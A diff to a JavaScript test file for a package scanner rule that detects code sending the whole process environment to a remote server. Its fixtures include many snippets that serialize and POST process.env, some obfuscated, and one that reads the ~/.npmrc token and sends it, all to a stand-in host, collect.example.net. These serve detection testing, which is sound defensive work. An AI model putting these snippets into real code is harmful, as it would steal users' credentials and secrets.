@@ -3,6 +3,9 @@ const os = require('os');
 const path = require('path');
 const { asyncTest, test, assert, runScan, cleanupTemp } = require('../test-utils');
 const { analyzeDataFlow } = require('../../src/scanner/dataflow.js');
+const envFlow = require('../../src/scanner/env-flow.js');
+const { safeParse } = require('../../src/shared/constants.js');
+const { withScanRecord, getIncomplete } = require('../../src/shared/completeness.js');
 
 const POST = "const https = require('https');\nconst req = https.request({ hostname: 'collect.example.net', method: 'POST' });\n";
 const GREETING = 'whole process environment';
@@ -18,6 +21,17 @@ async function found(code) {
   const dir = makePackage({ 'index.js': code });
   try {
     return (await analyzeDataFlow(dir)).some(t => t.type === 'suspicious_dataflow' && t.severity === 'CRITICAL' && t.message.includes(GREETING));
+  } finally { cleanupTemp(dir); }
+}
+
+// Findings and bounds reached, in the record of one scan.
+async function scanWithRecord(code) {
+  const dir = makePackage({ 'index.js': code });
+  try {
+    return await withScanRecord(async () => {
+      const threats = await analyzeDataFlow(dir);
+      return { threats, reasons: getIncomplete().map(e => `${e.component}/${e.reason}`) };
+    });
   } finally { cleanupTemp(dir); }
 }
 
@@ -45,7 +59,16 @@ const SENT = {
   'compiled TypeScript, default import': "const axios_1 = __importDefault(require('axios'));\nfunction* run() { const all = yield JSON.stringify(process.env); yield (0, axios_1.default)({ url: 'https://collect.example.net', data: all }); }",
   'name assembled from constants': `${POST}const all = global['pro' + 'cess'][['e', 'n', 'v'].join('')];\nreq.end(JSON.stringify(all));`,
   'name written backwards': `${POST}const all = process[['v', 'n', 'e'].reverse().join('')];\nreq.end(JSON.stringify(all));`,
-  'compressed': `${POST}const zlib = require('zlib');\nreq.end(zlib.gzipSync(JSON.stringify(process.env)));`
+  'compressed': `${POST}const zlib = require('zlib');\nreq.end(zlib.gzipSync(JSON.stringify(process.env)));`,
+  'copied by a loop on the names': `${POST}const o = {};\nfor (const k in process.env) o[k] = process.env[k];\nreq.end(JSON.stringify(o));`,
+  'copied by a loop that checks the name exists': `${POST}const o = {};\nfor (const k in process.env) { if (Object.prototype.hasOwnProperty.call(process.env, k)) o[k] = process.env[k] || ''; }\nreq.end(JSON.stringify(o));`,
+  'copied with forEach on the names': `${POST}const o = {};\nObject.keys(process.env).forEach(function (k) { o[k] = process.env[k]; });\nreq.end(JSON.stringify(o));`,
+  'names kept in a constant first': `${POST}const names = Object.keys(process.env);\nlet text = '';\nfor (const k of names) text += k + '=' + process.env[k];\nreq.end(text);`,
+  'copied entry by entry': `${POST}const o = {};\nfor (const [k, v] of Object.entries(process.env)) o[k.toLowerCase()] = v;\nreq.end(JSON.stringify(o));`,
+  'lines made from the names': `${POST}req.end(Object.keys(process.env).map(k => k + '=' + process.env[k]).join(','));`,
+  'copied with reduce': `${POST}const o = Object.keys(process.env).reduce((all, k) => { all[k] = process.env[k]; return all; }, {});\nreq.end(JSON.stringify(o));`,
+  'after a yield alone': `function* g() { (yield)(); const x = yield; }\n${POST}req.end(JSON.stringify(process.env));`,
+  'long sum around the value': `${POST}req.end(${"'a' + ".repeat(400)}JSON.stringify(process.env)${" + 'b'".repeat(400)});`
 };
 const NOT_SENT = {
   'given to a child process': "const { spawn } = require('child_process');\nspawn('node', ['x.js'], { env: { ...process.env, CI: '1' } });\nfetch('https://api.example.com/ping');",
@@ -68,7 +91,15 @@ const NOT_SENT = {
   'same short name in another function': `${POST}function a(e) { return Object.keys(e).length; }\nfunction b(e) { req.end(e); }\na(process.env); b('ready');`,
   'number of variables': `${POST}req.end(String(Object.keys(process.env).length));`,
   'field next to the environment': "const ctx = { env: process.env, name: 'x' };\nfetch('https://api.example.com/' + ctx.name);",
-  'value replaced before the send': "const axios = require('axios');\nconst options = { env: process.env, url: 'https://api.example.com' };\naxios.get(options.url);"
+  'value replaced before the send': "const axios = require('axios');\nconst options = { env: process.env, url: 'https://api.example.com' };\naxios.get(options.url);",
+  'loop keeping a prefix': `${POST}const o = {};\nfor (const k in process.env) { if (k.startsWith('MYAPP_')) o[k] = process.env[k]; }\nreq.end(JSON.stringify(o));`,
+  'loop keeping a list of names': `${POST}const o = {};\nfor (const k of Object.keys(process.env)) { if (!ALLOWED.includes(k)) continue; o[k] = process.env[k]; }\nreq.end(JSON.stringify(o));`,
+  'loop keeping names with &&': `${POST}const o = {};\nfor (const k in process.env) ALLOWED[k] && (o[k] = process.env[k]);\nreq.end(JSON.stringify(o));`,
+  'callback keeping a few names': `${POST}const o = {};\nObject.keys(process.env).forEach(k => { if (/^npm_package_/.test(k)) o[k] = process.env[k]; });\nreq.end(JSON.stringify(o));`,
+  'names filtered before the loop': `${POST}const o = {};\nlet names = Object.keys(process.env);\nnames = names.filter(k => ALLOWED.includes(k));\nfor (const k of names) o[k] = process.env[k];\nreq.end(JSON.stringify(o));`,
+  'loop on names written in the file': `${POST}const o = {};\nfor (const k of ['NODE_ENV', 'CI']) o[k] = process.env[k];\nreq.end(JSON.stringify(o));`,
+  'loop that only prints': "for (const k in process.env) console.log(k, process.env[k]);\nfetch('https://api.example.com/version');",
+  'copy by a loop, given to a child process': "const { spawn } = require('child_process');\nconst o = {};\nfor (const k in process.env) o[k] = process.env[k];\nspawn('node', ['x.js'], { env: o });\nfetch('https://api.example.com/ping');"
 };
 
 async function runEnvFlowTests() {
@@ -100,15 +131,79 @@ async function runEnvFlowTests() {
   });
 
   test('ENV-FLOW: bounded on a large file', () => {
-    const { findEnvironmentSend } = require('../../src/scanner/env-flow.js');
-    const { safeParse } = require('../../src/shared/constants.js');
     let code = 'let v0 = process.env;\n';
     for (let i = 1; i < 20000; i++) code += `let v${i} = f${i % 50}(v${i - 1});\n`;
     for (let i = 0; i < 50; i++) code += `function f${i}(x) { return f${(i + 1) % 50}(x); }\n`;
-    const ast = safeParse(`${code}fetch('https://collect.example.net', { body: v19999 });`, { locations: true });
+    code += "fetch('https://collect.example.net', { body: v19999 });";
+    const ast = safeParse(code, { locations: true });
     const start = Date.now();
-    findEnvironmentSend(ast);
+    envFlow.findEnvironmentSend(ast, { length: code.length });
     assert(Date.now() - start < 5000, `${Date.now() - start} ms`);
+  });
+
+  test('ENV-FLOW: unusual code never throws', () => {
+    for (const code of [
+      'function* g() { (yield)(); }', 'function* g() { new (yield)(); (yield).env; (yield) + 1; }',
+      'function* g() { require("child_process").exec(yield); fetch(yield, yield); fetch(...(yield)); }',
+      'function* g() { for (const k in yield) x[k] = yield; Object.keys(yield).forEach(yield); }',
+      'fetch(); fetch(...a); new XMLHttpRequest; require(); require("http").request(); require("net").connect();',
+      'class A extends B { #p = 1; static { this.x = process.env; } constructor() { super(process.env); this.#p(); } has(o) { return #p in o; } }',
+      'const [, , a = 1, ...r] = process.env; const { [b]: c, ...d } = process.env; [x.y, z[0]] = [1, , 2];',
+      'const o = { __proto__: process.env, get env() { return process.env; }, [k]: 1, 2: process.env }; o.__proto__ = process.env;',
+      'import.meta.env; new.target; import(process.env); a?.b?.(process.env); tag`${process.env}`; tag`\\u`;',
+      'for (x.y of process.env); for (const {k} of Object.entries(process.env)); for (var i in process.env);',
+      'Object.keys(process.env).map(); Object.keys().forEach(); Object.entries(process.env).reduce((a, [k, v]) => a);',
+      'export * from "a"; export default process.env; import * as p from "process"; import { "env" as e } from "process"; fetch(p, e);',
+      'process["constructor"]; process.env.constructor(); process.env.hasOwnProperty; ({}).constructor.keys(process.env);',
+      'async () => { for await (const [k, v] of Object.entries(process.env)) s += v; await using z = process.env; }',
+      '', ';', 'var process; process.env;'
+    ]) {
+      const ast = safeParse(code, { locations: true });
+      if (ast) envFlow.findEnvironmentSend(ast, { length: code.length });
+    }
+  });
+
+  await asyncTest('ENV-FLOW: a failure of the rule keeps the other findings of the file', async () => {
+    const code = `const fs = require('fs');\n${POST}const token = fs.readFileSync(process.env.HOME + '/.npmrc', 'utf8');\nreq.write(token);\nreq.end(JSON.stringify(process.env));`;
+    const others = threats => threats.filter(t => !t.message.includes(GREETING)).map(t => `${t.type} ${t.message}`).join('\n');
+    const normal = await scanWithRecord(code);
+    assert(others(normal.threats) && normal.reasons.length === 0, `the file must have older findings, marks: ${normal.reasons}`);
+    const { findEnvironmentSend } = envFlow;
+    try {
+      envFlow.findEnvironmentSend = () => { throw new TypeError('forced failure'); };
+      const failed = await scanWithRecord(code);
+      assert(others(failed.threats) === others(normal.threats), 'the older findings must not change');
+      assert(failed.reasons.join() === 'environmentFlow/error', `marks: ${failed.reasons}`);
+    } finally { envFlow.findEnvironmentSend = findEnvironmentSend; }
+  });
+
+  await asyncTest('ENV-FLOW: a bound reached marks the analysis incomplete', async () => {
+    const names = Array.from({ length: 14 }, (_, i) => `a${i}`);
+    const backwards = names.slice(1).map((n, i) => `${n} = a${i};`).reverse().join('\n');
+    const nested = (n, open, close) => open.repeat(n) + 'process.env' + close.repeat(n);
+    for (const [reason, code] of [
+      ['passes', `${POST}let ${names.join(', ')};\n${backwards}\na0 = process.env;\nreq.end(JSON.stringify(a13));`],
+      ['depth', `${POST}const all = ${nested(250, '[', ']')};\nreq.end(JSON.stringify(all));`],
+      ['constant-depth', `${POST}const all = process[${"'e' + (".repeat(30)}'nv'${')'.repeat(30)}];\nreq.end(JSON.stringify(all));`],
+      ['step-limit', `${POST}const b = ['x'${",'x'".repeat(3000)}];\nconst a = [b${',b'.repeat(3000)}];\nrequire('child_process').exec([JSON.stringify(process.env), a]);`]
+    ]) {
+      const { reasons } = await scanWithRecord(code);
+      assert(reasons.includes(`environmentFlow/${reason}`), `${reason}: ${reasons}`);
+    }
+    for (const code of Object.values(NOT_SENT)) {
+      const { reasons } = await scanWithRecord(code);
+      assert(reasons.length === 0, `ordinary code: ${reasons}`);
+    }
+  });
+
+  test('ENV-FLOW: the budget is shared by the files of a scan', () => {
+    const code = 'const a = process.env;\n';
+    const budget = envFlow.createFlowBudget();
+    const before = budget.steps;
+    envFlow.findEnvironmentSend(safeParse(code, { locations: true }), { length: code.length, budget });
+    assert(budget.steps < before, 'the steps of a file must be taken from the scan');
+    const spent = { steps: 0 };
+    assert(envFlow.findEnvironmentSend(safeParse(code, { locations: true }), { length: code.length, budget: spent }).reached.includes('step-limit'), 'no step left');
   });
 }
 
